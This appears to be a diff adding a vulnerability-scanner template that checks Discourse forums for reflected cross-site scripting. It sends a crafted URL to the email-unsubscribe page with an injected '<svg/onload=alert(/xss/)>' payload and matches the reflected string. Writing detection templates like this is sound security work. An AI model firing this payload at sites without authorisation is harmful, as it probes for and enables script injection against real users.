@@ -1,0 +1,27 @@
+id: discourse-xss
+info:
+  name: Discourse - Cross-Site Scripting
+  severity: high
+  tags:
+  - xss
+  - discourse
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/email/unsubscribed?email=test@gmail.com%27\%22%3E%3Csvg/onload=alert(/xss/)%3E'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    condition: or
+    words:
+    - <svg/onload=alert(/xss/)>
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
